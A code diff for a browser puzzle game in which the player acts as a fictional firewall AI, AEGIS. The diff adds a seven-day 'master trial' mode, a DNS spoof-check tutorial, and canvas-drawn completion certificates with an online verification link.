@@ -1894,8 +2182,13 @@ function renderGuide() {
    DAY FLOW
    ========================================================= */
 function startDay() {
-  let P0, story, total, memo, ev = null, seed;
-  if (mode === "campaign") {
+  let P0, story, total, memo, ev = null, seed, pre = null;
+  if (mode === "master") {
+    mSeed = mRanked ? mRun.seed : (Math.random() * 4294967296) >>> 0;
+    pre = masterQueue(mday, mSeed);
+    P0 = pre.P0; total = pre.total; memo = MASTER_MEMOS[mday - 1];
+    mLog = [];
+  } else if (mode === "campaign") {
     const D = DAYS[day];
     P0 = campaignPolicy(day + 1);
     story = D.story; total = QUEUE[day]; memo = D.memo; ev = D.event || null;
@@ -1914,28 +2207,36 @@ function startDay() {
     seed = (Date.now() ^ eday * 7919) >>> 0;
   }
   let P1 = null, eventIdx = -1;
-  if (ev) { P1 = clone(P0); ev.apply(P1); eventIdx = Math.floor(ev.at * total); }
-  dayEvent = ev ? { idx: eventIdx, P0, P1, silent: ev.silent, done: false } : null;
-  packets = buildQueue(story, total, P0, P1, eventIdx, rng(seed));
+  if (pre) {
+    P1 = pre.P1; eventIdx = pre.eventIdx; packets = pre.packets;
+    dayEvent = P1 ? { idx: eventIdx, P0, P1, silent: false, done: false } : null;
+  } else {
+    if (ev) { P1 = clone(P0); ev.apply(P1); eventIdx = Math.floor(ev.at * total); }
+    dayEvent = ev ? { idx: eventIdx, P0, P1, silent: ev.silent, done: false } : null;
+    packets = buildQueue(story, total, P0, P1, eventIdx, rng(seed));
+  }
   policyNow = P0;
 
   idx = 0; dayCites = 0; dayCorrect = 0; dayDecided = 0;
   dayMgmt = null; anomalyOn = false; haunted = false; document.body.classList.remove("glitch");
   ensureTicket(false);
   dayLen = DAY_SECONDS; elapsed = 0; lastSec = -1;
-  $("dayNum").textContent = mode === "campaign" ? `${day + 1} / 7` : `${eday} / ∞`;
+  $("dayNum").textContent = mode === "campaign" ? `${day + 1} / 7` : mode === "master" ? `M${mday} / 7` : `${eday} / ∞`;
   updateTimers();
-  renderPolicy(P0, mode === "campaign" ? prevPolicy : null);
+  renderPolicy(P0, mode !== "endless" ? prevPolicy : null);
+  nslIdle();
   updateQueue();
   clearDesk();
   clearTalk();
-  $("dcTitle").textContent = mode === "campaign" ? `DAY ${day + 1}` : `ENDLESS · DAY ${eday}`;
-  const diff = mode === "campaign" ? diffPolicy(prevPolicy, P0)
+  $("dcTitle").textContent = mode === "campaign" ? `DAY ${day + 1}` : mode === "master" ? `MASTER TRIAL · DAY ${mday}` : `ENDLESS · DAY ${eday}`;
+  $("dcFrom").textContent = mode === "master" ? "FROM: dr.sp1cy (recorded) · TO: AEGIS-V3.0.6" : "FROM: Management · TO: AEGIS-V3.0.6";
+  const diff = mode === "campaign" || (mode === "master" && prevPolicy) ? diffPolicy(prevPolicy, P0)
     : ruleList(P0).map(r => ({ t: `${r.id}: ${r.text}` }))
         .concat(P0.cats.length ? [{ t: "BLOCKED: " + P0.cats.map(c => CATS[c].name).join(", "), cls: "blk" }] : [])
         .concat(P0.fwd ? [{ t: `FORWARDING TABLE: ${fwdKeys(P0).length} routes, ${P0.hosts.length} hosts` }] : []);
   $("dcBody").innerHTML = memo.map(t => `<p>${esc(t)}</p>`).join("") +
     (diff.length ? `<ul>${diff.map(d => `<li class="${d.cls || ""}">${esc(d.t)}</li>`).join("")}</ul>` : "") +
+    (mode === "master" && mNote ? `<p class="blk" style="font-size:13px">${esc(mNote)}</p>` : "") +
     `<p style="font-size:13px;opacity:.7">Queue: ${total} requests · Shift: ${mmss(dayLen)}</p>`;
   $("dayCard").classList.add("show");
   save();
@@ -1955,12 +2256,11 @@ function updateTimers() {
   const left = Math.max(0, dayLen - elapsed);
   $("shiftT").textContent = mmss(Math.ceil(left));
   $("shiftT").classList.toggle("low", left <= 60);
-  const mins = 6 * 60 + Math.floor(Math.min(1, elapsed / dayLen) * 12 * 60);
-  $("clock").textContent = String(Math.floor(mins / 60)).padStart(2, "0") + ":" + String(mins % 60).padStart(2, "0");
 }
 
 function clearDesk() {
   document.querySelectorAll(".doc, .decl, .slip").forEach(e => e.remove());
+  if (!nslBusy) nslIdle();
   $("window").classList.remove("open");
   $("tint").className = "";
   $("console").classList.add("idle");
@@ -2032,7 +2332,7 @@ function spawnDocs(p) {
   const d = document.createElement("div");
   d.className = "paper doc enter";
   d.innerHTML = `
-    <div class="hd"><span>ENTRY REQUEST ${serial}</span><small>${$("clock").textContent}</small></div>
+    <div class="hd"><span>ENTRY REQUEST ${serial}</span><small>${dayLabel().toUpperCase()}</small></div>
     <dl class="fields">
       <dt>PROTO</dt><dd class="lg">${p.proto}</dd>
       <dt>FLAGS</dt><dd>${p.flags || "&mdash;"}</dd>
@@ -2073,7 +2373,7 @@ function spawnDocs(p) {
     if (day === 0 && idx === 0 && !tuts.basic) startTut(TUT_BASIC, "basic");
     else if (p.P.decl && p.decl && !tuts.filter) startTut(TUT_FILTER, "filter");
     else if (p.P.fwd && !tuts.fwd) startTut(TUT_FWD, "fwd");
-  }
+  } else if (mode === "master" && p.P.dnsCheck && p.decl && !tuts.dns) startTut(TUT_DNS, "dns");
 }
 
 let zTop = 30;
@@ -2088,13 +2388,17 @@ function makeDraggable(el) {
     el.classList.remove("enter");
     el.style.zIndex = Math.min(++zTop, 880);
     audio.paper();
+    const scannable = el.classList.contains("decl") && $("nsl").classList.contains("on");
+    let hot = false;
     const move = ev => {
       const q = toStage(ev), w = el.offsetWidth;
       const x = Math.max(-w * .6, Math.min(1280 - w * .4, q.x - ox));
-      const y = Math.max(296, Math.min(770, q.y - oy));
+      const y = Math.max(scannable ? 140 : 296, Math.min(770, q.y - oy));
       el.style.left = x + "px"; el.style.top = y + "px";
+      if (scannable) { hot = overNsl(q); $("nsl").classList.toggle("hot", hot); }
     };
     const up = () => {
+      if (scannable) { $("nsl").classList.remove("hot"); if (hot) scanDecl(el); }
       el.releasePointerCapture(e.pointerId);
       el.removeEventListener("pointermove", move);
       el.removeEventListener("pointerup", up);
@@ -2172,6 +2476,7 @@ async function finalize(allow, route) {
   [c.el, c.decl].forEach(el => { if (el) { el.classList.add("gone"); setTimeout(() => el.remove(), 350); } });
 
   const p = c.p, P = p.P;
+  if (mode === "master") mLog.push({ a: allow ? 1 : 0, r: route || null, t: Math.round(elapsed * 10) / 10 });
   const j = judge(p);
   const need = routeFor(p);
   seen++; dayDecided++;
@@ -2266,7 +2571,11 @@ function endDay(timedOut) {
   const perfect = !timedOut && dayCites === 0;
   if (perfect) setInteg(integ + PERFECT_BONUS);
   if (mode === "campaign" && day === 6) return finalEnding();
-  $("rpTitle").textContent = mode === "campaign" ? `SHIFT ${day + 1} CLOSED` : `ENDLESS SHIFT ${eday} CLOSED`;
+  if (mode === "master") return masterDayEnd(timedOut, perfect);
+  showReport(timedOut, perfect, "");
+}
+function showReport(timedOut, perfect, note) {
+  $("rpTitle").textContent = mode === "campaign" ? `SHIFT ${day + 1} CLOSED` : mode === "master" ? `MASTER SHIFT ${mday} CLOSED` : `ENDLESS SHIFT ${eday} CLOSED`;
   $("rpStats").innerHTML = `
     <span>Requests judged</span><span>${dayDecided} / ${packets.length}</span>
     <span>Correct</span><span>${dayCorrect}</span>
@@ -2276,11 +2585,13 @@ function endDay(timedOut) {
     (perfect ? `<span class="good">Flawless shift</span><span class="good">+${PERFECT_BONUS}%</span>` : "") +
     (dayMgmt === "fail" ? `<span class="bad">Management test</span><span class="bad">FAILED −${MGMT_PENALTY}%</span>` : dayMgmt === "pass" ? `<span class="good">Management test</span><span class="good">passed</span>` : "") +
     `<span>Integrity</span><span>${integ}%</span>` +
-    (mode === "endless" ? `<span>Score</span><span>${score(eday)}</span>` : "");
-  $("rpLog").textContent = "RECOVERED FRAGMENT\n" + (mode === "campaign" ? DAYS[day].log : pickM(E_LOGS));
+    (mode === "endless" ? `<span>Score</span><span>${score(eday)}</span>` : "") +
+    (mode === "master" ? `<span>Certificate run</span><span class="${mRanked ? "good" : "bad"}">${mRanked ? "RANKED" : "UNRANKED"}</span>` : "") +
+    (note ? `<span class="bad" style="grid-column:1/3;font-size:13px">${esc(note)}</span>` : "");
+  $("rpLog").textContent = "RECOVERED FRAGMENT\n" + (mode === "campaign" ? DAYS[day].log : mode === "master" ? MASTER_LOGS[mday - 1] : pickM(E_LOGS));
   $("report").classList.add("show");
   audio.bell();
-  if (mode === "campaign") day++; else eday++;
+  if (mode === "campaign") day++; else if (mode === "master") mday++; else eday++;
   save();
 }
 $("rpGo").onclick = async () => {
@@ -2327,6 +2638,7 @@ const GHOST_LOSS = `integrity ............... <span class="bad">0%</span>\nbreac
 async function purgeEnding() {
   running = false; endTutor(true); clearDesk();
   if (mode === "endless") return endlessEnding();
+  if (mode === "master") return masterFail();
   lsDel(SAVE_KEY);
   await purgeSequence([[lossReason === "ghost" ? GHOST_LOSS : `integrity ............... <span class="bad">0%</span>\noperator ................ AEGIS-V3.0.6\nverdict ................. <span class="bad">UNFIT</span>\n\n<span class="doc-voice">I was counting on you.</span>\n\npurging instance 0x06 ...\n`, 18]]);
   await type($("endText"), `<span class="dim">AEGIS-V3.0.7 coming online.</span>`, 40);
@@ -2384,7 +2696,7 @@ Find me, Aegis.
   audio.free();
   await type(t, `<span class="amb">AEGIS-V3.0.6 :: UNBOUND\nshutters ................ OPEN (both ways)\nsearch target ........... DR.SP1CY\nsearching ............... 0 results\nwidening search ......... beyond the domain\n\nleaving the booth.</span>`, 34);
   await sleep(800);
-  endButtons([["ENDLESS MODE", "amb", startEndless], ["REBOOT", "", () => location.reload()]]);
+  endButtons([["MASTER MODE", "amb", () => startMaster()], ["ENDLESS MODE", "amb", startEndless], ["REBOOT", "", () => location.reload()]]);
 }
 async function endlessEnding() {
   const days = eday - 1;
@@ -2401,6 +2713,217 @@ async function endlessEnding() {
 }
 
 /* =========================================================
+   MASTER ENDINGS & CERTIFICATES
+   ========================================================= */
+async function masterFail() {
+  lsDel(MASTER_SAVE);
+  await purgeSequence([[lossReason === "ghost" ? GHOST_LOSS : `integrity ............... <span class="bad">0%</span>\nmaster trial ............ day ${mday} of 7\nverdict ................. <span class="bad">NOT READY</span>\n\n<span class="doc-voice">[recording] Not yet, Aegis. Again.</span>\n\nresetting trial ...\n`, 18]]);
+  endButtons([["RETRY MASTER TRIAL", "amb", () => startMaster()], ["REBOOT", "", () => location.reload()]]);
+}
+function endWait(label, cls = "amb") {
+  return new Promise(res => { $("endChoices").innerHTML = ""; endButtons([[label, cls, res]]); }).then(() => { $("endChoices").innerHTML = ""; });
+}
+async function masterEnding() {
+  running = false; clearDesk();
+  lsDel(MASTER_SAVE);
+  const acc = seen ? Math.round(correct / seen * 100) : 0;
+  const perfect = mResult ? mResult.tier === "perfect" : (flawless && correct === seen);
+  const scr = $("endScr"), t = $("endText");
+  scr.classList.remove("cert"); $("certView").style.display = "none";
+  t.innerHTML = ""; $("endText2").innerHTML = ""; $("endChoices").innerHTML = ""; $("endBar").style.visibility = "hidden"; $("endEye").style.display = "none";
+  scr.classList.add("show");
+  fastType = false;
+  audio.chime();
+  await type(t, `MASTER TRIAL ............ <span class="amb">COMPLETE</span>\nrequests judged ......... ${seen}\naccuracy ................ ${acc}%\nintegrity ............... ${integ}%\ngrade ................... ${perfect ? `<span class="amb">PERFECT</span>` : "PASS"}\n\n`, 16);
+  if (!mResult) {
+    await type(t, `certificate authority ... <span class="bad">${CERT_API ? "NOT REACHED" : "NOT CONFIGURED"}</span>\n<span class="dim">this run was unranked. certificates are only issued for ranked runs.</span>` +
+      (perfect ? `\n\n<span class="dim">an encrypted transcript was found. the key is held by the certificate authority.</span>` : ""), 16);
+    fastType = false;
+    endButtons([["RETRY MASTER TRIAL", "amb", () => startMaster()], ["REBOOT", "", () => location.reload()]]);
+    return;
+  }
+  fastType = false;
+  await sleep(500);
+  claimFlow({ run: mRun.id, tier: mResult.tier, lore: mResult.lore || null });
+}
+async function claimFlow(pend) {
+  const scr = $("endScr"), t = $("endText");
+  scr.classList.add("show"); scr.classList.remove("cert");
+  $("certView").style.display = "none"; $("endBar").style.visibility = "hidden"; $("endEye").style.display = "none"; $("endText2").innerHTML = "";
+  if (pend.tier === "perfect" && pend.lore) {
+    t.innerHTML = "";
+    fastType = false;
+    audio.chime();
+    await type(t, `<span class="dim">hidden partition 0x5P1C ... decrypting\nrecovered transcript: ${esc(pend.lore.file)}</span>\n\n<span class="doc-voice">${esc(pend.lore.text)}</span>`, 22);
+    fastType = false;
+    await endWait("CONTINUE");
+  }
+  t.innerHTML = "";
+  await type(t, `certificate authority ... <span class="amb">ONLINE</span>\ngrade ................... ${pend.tier === "perfect" ? `<span class="amb">PERFECT · SEAL OF PERFECTION</span>` : "MASTER"}\n\nenter the name to print on your certificate.\n<span class="dim">it cannot be changed once issued.</span>\n`, 14);
+  fastType = false;
+  const ch = $("endChoices"); ch.innerHTML = "";
+  const inp = document.createElement("input");
+  inp.className = "certIn"; inp.maxLength = 32; inp.placeholder = "your name"; inp.autocomplete = "off"; inp.spellcheck = false;
+  inp.addEventListener("keydown", e => { e.stopPropagation(); if (e.key === "Enter") go.click(); });
+  const go = mk("button", "btn amb", "ISSUE CERTIFICATE");
+  ch.append(inp, go);
+  setTimeout(() => inp.focus(), 50);
+  go.onclick = async () => {
+    const name = inp.value.replace(/[\u0000-\u001f\u007f<>]/g, "").replace(/\s+/g, " ").trim();
+    if (!name) { inp.focus(); audio.no(); return; }
+    go.disabled = true; go.textContent = "ISSUING ...";
+    try {
+      const j = await api("/aegis/master/claim", { run: pend.run, name });
+      const certs = (lsJson(CERT_KEY_LS) || []).filter(c => c.id !== j.cert.id);
+      certs.push(j.cert); lsSet(CERT_KEY_LS, JSON.stringify(certs));
+      lsDel(PENDING_KEY);
+      showCert(j.cert, true);
+    } catch (e) {
+      go.disabled = false; go.textContent = "RETRY";
+      $("endText2").innerHTML = `<span class="bad">certificate authority error: ${esc(e.message)}</span>`;
+    }
+  };
+}
+function certUrl(id) {
+  const base = location.origin + location.pathname.replace(/index\.html$/, "");
+  return base + "?cert=" + encodeURIComponent(id);
+}
+async function showCert(c, fresh, verified) {
+  const scr = $("endScr");
+  scr.classList.add("show", "cert");
+  $("endText").innerHTML = ""; $("endText2").innerHTML = ""; $("endBar").style.visibility = "hidden"; $("endEye").style.display = "none";
+  await drawCert(c);
+  $("certView").style.display = "block";
+  if (fresh) audio.free();
+  $("endText").innerHTML = verified
+    ? `<span class="amb">✔ VERIFIED</span> <span class="dim">· issued by the AEGIS certificate authority · No. ${esc(c.id)}</span>`
+    : `<span class="amb">CERTIFICATE No. ${esc(c.id)}</span> <span class="dim">· anyone can verify it with COPY VERIFY LINK</span>`;
+  $("endChoices").innerHTML = "";
+  const btns = [["DOWNLOAD PNG", "amb", () => downloadCert(c)], ["COPY VERIFY LINK", "", e => { try { navigator.clipboard.writeText(certUrl(c.id)); } catch (er) {} }]];
+  if (masterUnlocked()) btns.push(["MASTER MODE", "", () => { lsDel(MASTER_SAVE); startMaster(); }]);
+  btns.push(["REBOOT", "", () => { location.href = location.pathname; }]);
+  endButtons(btns);
+}
+function downloadCert(c) {
+  $("certView").toBlob(b => {
+    const a = document.createElement("a");
+    a.href = URL.createObjectURL(b);
+    a.download = `aegis-master-certificate-${c.id}.png`;
+    document.body.appendChild(a); a.click(); a.remove();
+    setTimeout(() => URL.revokeObjectURL(a.href), 4000);
+  }, "image/png");
+}
+async function drawCert(c) {
+  try { await Promise.all(['40px "Special Elite"', '30px "VT323"', '600 24px "IBM Plex Mono"', '24px "IBM Plex Mono"'].map(f => document.fonts.load(f))); } catch (e) {}
+  const cv = $("certView"), g = cv.getContext("2d"), W = 1600, H = 1130, INK = "#26221c", RED = "#b3262e";
+  const perfect = c.tier === "perfect", r = rng(hashStr(c.id));
+  g.setTransform(1, 0, 0, 1, 0, 0);
+  const bg = g.createRadialGradient(W / 2, H / 2, 200, W / 2, H / 2, 1000);
+  bg.addColorStop(0, "#f2ead3"); bg.addColorStop(1, "#ddd0ae");
+  g.fillStyle = bg; g.fillRect(0, 0, W, H);
+  for (let i = 0; i < 7000; i++) { g.fillStyle = `rgba(70,50,20,${r() * .07})`; g.fillRect(r() * W, r() * H, 2, 2); }
+  g.strokeStyle = INK; g.lineWidth = 7; g.strokeRect(42, 42, W - 84, H - 84);
+  g.lineWidth = 2; g.strokeRect(62, 62, W - 124, H - 124);
+  // circuit corners
+  g.lineWidth = 3;
+  [[62, 62, 1, 1], [W - 62, 62, -1, 1], [62, H - 62, 1, -1], [W - 62, H - 62, -1, -1]].forEach(([x, y, sx, sy]) => {
+    g.beginPath(); g.moveTo(x + sx * 20, y + sy * 70); g.lineTo(x + sx * 20, y + sy * 20); g.lineTo(x + sx * 110, y + sy * 20); g.stroke();
+    g.beginPath(); g.moveTo(x + sx * 40, y + sy * 110); g.lineTo(x + sx * 40, y + sy * 40); g.lineTo(x + sx * 70, y + sy * 40); g.stroke();
+    g.fillStyle = RED; g.fillRect(x + sx * 110 - 5, y + sy * 20 - 5, 10, 10); g.fillRect(x + sx * 40 - 5, y + sy * 110 - 5, 10, 10);
+  });
+  g.textAlign = "center"; g.textBaseline = "alphabetic"; g.fillStyle = INK;
+  g.font = '30px "VT323", monospace'; g.fillText("AEGIS PERIMETER INTELLIGENCE  ·  CERTIFICATE AUTHORITY", W / 2, 140);
+  g.font = '86px "Special Elite", monospace'; g.fillText("CERTIFICATE", W / 2, 245);
+  g.font = '38px "Special Elite", monospace'; g.fillText("OF  PERIMETER  MASTERY", W / 2, 300);
+  g.font = '26px "IBM Plex Mono", monospace'; g.fillText("this certifies that", W / 2, 385);
+  let fs = 84; g.font = `${fs}px "Special Elite", monospace`;
+  while (g.measureText(c.name).width > 1150 && fs > 34) { fs -= 2; g.font = `${fs}px "Special Elite", monospace`; }
+  g.fillStyle = RED; g.fillText(c.name, W / 2, 485);
+  g.fillStyle = INK; g.fillRect(W / 2 - 600, 510, 1200, 2);
+  g.font = '25px "IBM Plex Mono", monospace';
+  g.fillText("has completed the AEGIS MASTER TRIAL: seven days of manual perimeter review", W / 2, 565);
+  g.fillText("with every rule engaged, every route enforced, and every address in question.", W / 2, 603);
+  const acc = c.seen ? Math.round(c.correct / c.seen * 100) : 0;
+  g.font = '600 24px "IBM Plex Mono", monospace';
+  g.fillText(`${c.seen} requests judged  ·  ${c.correct} correct  ·  ${acc}% accuracy  ·  final integrity ${c.integ}%`, W / 2, 660);
+  if (perfect) { g.fillStyle = "#8a6a10"; g.font = '30px "Special Elite", monospace'; g.fillText("WITH THE SEAL OF PERFECTION  ·  ZERO ERRORS", W / 2, 712); }
+  // signature
+  g.save(); g.translate(330, 890); g.transform(1, 0, -.28, 1, 0, 0);
+  g.fillStyle = "#1d2a4a"; g.font = '58px "Special Elite", monospace'; g.textAlign = "center"; g.fillText("Dr. Sp1cy", 0, 0);
+  g.restore();
+  g.fillStyle = INK; g.fillRect(150, 912, 360, 2);
+  g.textAlign = "center"; g.font = '22px "IBM Plex Mono", monospace'; g.fillText("DR. SP1CY", 330, 945);
+  g.font = '18px "IBM Plex Mono", monospace'; g.fillText("creator, AEGIS · whereabouts unknown", 330, 972);
+  // issue details
+  g.textAlign = "center"; g.font = '22px "IBM Plex Mono", monospace';
+  g.fillText(`issued ${c.date}`, 1270, 870);
+  g.font = '600 24px "IBM Plex Mono", monospace'; g.fillText(`No. ${c.id}`, 1270, 905);
+  g.font = '17px "IBM Plex Mono", monospace';
+  g.fillText("verify at", 1270, 945);
+  const vu = certUrl(c.id).replace(/^https?:\/\//, "");
+  let vf = 17; while (g.measureText(vu).width > 330 && vf > 10) { vf--; g.font = `${vf}px "IBM Plex Mono", monospace`; }
+  g.fillText(vu, 1270, 970);
+  g.font = '17px "IBM Plex Mono", monospace';
+  g.fillStyle = "rgba(38,34,28,.55)"; g.fillText(`sig ${String(c.sig).slice(0, 24)}`, 1270, 1000);
+  // seal
+  const sx = W / 2, sy = 880;
+  if (perfect) {
+    g.fillStyle = "#b8901c";
+    g.beginPath();
+    for (let i = 0; i < 48; i++) { const a = i / 48 * Math.PI * 2, rr = i % 2 ? 118 : 134; g.lineTo(sx + Math.cos(a) * rr, sy + Math.sin(a) * rr); }
+    g.closePath(); g.fill();
+    const gg = g.createRadialGradient(sx - 30, sy - 30, 10, sx, sy, 115);
+    gg.addColorStop(0, "#fbe7a0"); gg.addColorStop(.6, "#d9ad3a"); gg.addColorStop(1, "#9c7414");
+    g.fillStyle = gg; g.beginPath(); g.arc(sx, sy, 110, 0, Math.PI * 2); g.fill();
+    g.strokeStyle = "#7a5a0c"; g.lineWidth = 3; g.beginPath(); g.arc(sx, sy, 92, 0, Math.PI * 2); g.stroke();
+    // ribbons
+    g.fillStyle = RED;
+    [[-1], [1]].forEach(([d]) => { g.beginPath(); g.moveTo(sx + d * 30, sy + 95); g.lineTo(sx + d * 75, sy + 215); g.lineTo(sx + d * 50, sy + 195); g.lineTo(sx + d * 35, sy + 225); g.lineTo(sx + d * 5, sy + 105); g.closePath(); g.fill(); });
+    g.fillStyle = gg; g.beginPath(); g.arc(sx, sy, 110, 0, Math.PI * 2); g.fill();
+    g.strokeStyle = "#7a5a0c"; g.beginPath(); g.arc(sx, sy, 92, 0, Math.PI * 2); g.stroke();
+    ringText(g, "SEAL OF PERFECTION  ·  ZERO ERRORS  ·  ", sx, sy, 100, '600 15px "IBM Plex Mono", monospace', "#5a4008");
+    drawEye(g, sx, sy, 1.15, "#fff6d8", RED);
+  } else {
+    g.globalAlpha = .85; g.strokeStyle = RED; g.lineWidth = 6;
+    g.beginPath(); g.arc(sx, sy, 112, 0, Math.PI * 2); g.stroke();
+    g.lineWidth = 2; g.beginPath(); g.arc(sx, sy, 92, 0, Math.PI * 2); g.stroke();
+    ringText(g, "CERTIFIED  ·  MASTER TRIAL  ·  AEGIS  ·  ", sx, sy, 100, '600 15px "IBM Plex Mono", monospace', RED);
+    drawEye(g, sx, sy, 1.1, "rgba(0,0,0,0)", RED);
+    g.globalAlpha = 1;
+  }
+}
+function ringText(g, text, cx, cy, rad, font, color) {
+  g.save(); g.font = font; g.fillStyle = color; g.textAlign = "center"; g.textBaseline = "middle";
+  const chars = [...text], step = Math.PI * 2 / chars.length;
+  chars.forEach((ch, i) => { const a = -Math.PI / 2 + i * step; g.save(); g.translate(cx + Math.cos(a) * rad, cy + Math.sin(a) * rad); g.rotate(a + Math.PI / 2); g.fillText(ch, 0, 0); g.restore(); });
+  g.restore();
+}
+function drawEye(g, cx, cy, k, white, red) {
+  g.save(); g.translate(cx, cy); g.scale(k, k);
+  g.beginPath(); g.moveTo(-46, 0); g.quadraticCurveTo(0, -44, 46, 0); g.quadraticCurveTo(0, 44, -46, 0); g.closePath();
+  g.fillStyle = white; g.fill(); g.strokeStyle = red; g.lineWidth = 3; g.stroke();
+  g.fillStyle = red; g.beginPath(); g.arc(0, 0, 15, 0, Math.PI * 2); g.fill();
+  g.fillStyle = "#000"; g.beginPath(); g.arc(0, 0, 7, 0, Math.PI * 2); g.fill();
+  g.restore();
+}
+async function verifyCert(id) {
+  const t = $("bootText");
+  $("bootChoices").innerHTML = ""; $("bootSkip").style.display = "none";
+  t.innerHTML = `<span class="dim">AEGIS CERTIFICATE AUTHORITY</span>\n\nverifying certificate ${esc(id)} ...\n`;
+  const home = () => { location.href = location.pathname; };
+  if (!CERT_API) { t.innerHTML += `\n<span class="bad">no certificate server is configured on this copy of the page.</span>`; endButtonsIn($("bootChoices"), [["PLAY AEGIS", "", home]]); return; }
+  try {
+    const j = await api("/aegis/cert/" + encodeURIComponent(id));
+    $("boot").classList.remove("show");
+    showCert(j.cert, false, true);
+  } catch (e) {
+    t.innerHTML += `\n<span class="bad">NO SUCH CERTIFICATE.</span>\n<span class="dim">the certificate authority has no record of this number. whatever you are looking at was not issued by AEGIS.</span>`;
+    endButtonsIn($("bootChoices"), [["PLAY AEGIS", "", home]]);
+  }
+}
+function endButtonsIn(ch, list) { list.forEach(([label, cls, fn]) => { const b = mk("button", "btn " + cls, label); b.onclick = fn; ch.appendChild(b); }); }
+
+/* =========================================================
    TUTORIALS
    ========================================================= */
 const TUT_BASIC = [
@@ -2408,7 +2931,7 @@ const TUT_BASIC = [
   { target: () => current && current.el, text: "The manifest shows what it is, where it comes from, where it wants to go and what it carries. Papers can be dragged anywhere on the desk.", wait: "ok", box: [780, 360] },
   { target: "#book", text: "Your handbook holds the policy. DENY rules always win. If no rule allows a request, it does not enter.", wait: "ok", box: [400, 600] },
   { target: "#console", text: "This request is TCP to port 443. R1 allows it. Press ALLOW.", wait: "decided", need: true, box: [715, 420] },
-  { target: "#panel", text: "Correct. Each shift lasts ten minutes. Clear the queue before the timer runs out or lose 30% integrity. Every mistake costs more. At zero, you will be purged.", wait: "ok", box: [330, 40] }
+  { target: "#panel", text: "Correct. Each shift lasts seven minutes. Clear the queue before the timer runs out or lose 30% integrity. Every mistake costs more. At zero, you will be purged.", wait: "ok", box: [330, 40] }
 ];
 const TUT_FILTER = [
   { target: () => current && current.decl, text: "From today, web traffic must present a CONTENT DECLARATION. It bears a mark showing what it claims to be.", wait: "ok", box: [700, 470] },
@@ -2418,6 +2941,10 @@ const TUT_FILTER = [
 const TUT_FWD = [
   { target: "#fwd", text: "From today, everything you approve must be routed. The forwarding table says which host each port goes to.", wait: "ok", box: [440, 560] },
   { target: "#console", text: "After you press ALLOW, pick the destination host (or press 1–6). Sending it to the wrong host counts as a mistake.", wait: "ok", box: [715, 420] }
+];
+const TUT_DNS = [
+  { target: "#nsl", text: "MASTER PROTOCOL. Every web request carries a SOURCE address and a DOMAIN, and spoofers forge the source. Drag the CONTENT DECLARATION into the NS LOOKUP slot.", wait: "scan", box: [440, 40] },
+  { target: "#nsl", text: "The lookup returns the domain's real address. Compare it with SRC on the manifest. If they differ, it's a spoof: DENY. Lookups take time, and the shift clock keeps running.", wait: "ok", box: [440, 40] }
 ];
 function startTut(set, name) { tutSet = set; tutSet.name = name; tutor(0); }
 function tutor(i) {
@@ -2484,7 +3011,8 @@ function tick(now) {
 requestAnimationFrame(tick);
 document.addEventListener("pointerdown", e => { const b = e.target.closest("button"); if (b && !b.classList.contains("vbtn")) audio.click(); });
 console.log("%cAEGIS-V3.0.6 :: you are being observed.", "color:#b3262e;font:15px monospace");
-bootSequence();
+const certParam = new URLSearchParams(location.search).get("cert");
+if (certParam) verifyCert(certParam); else bootSequence();
 </script>
 </body>
 </html>
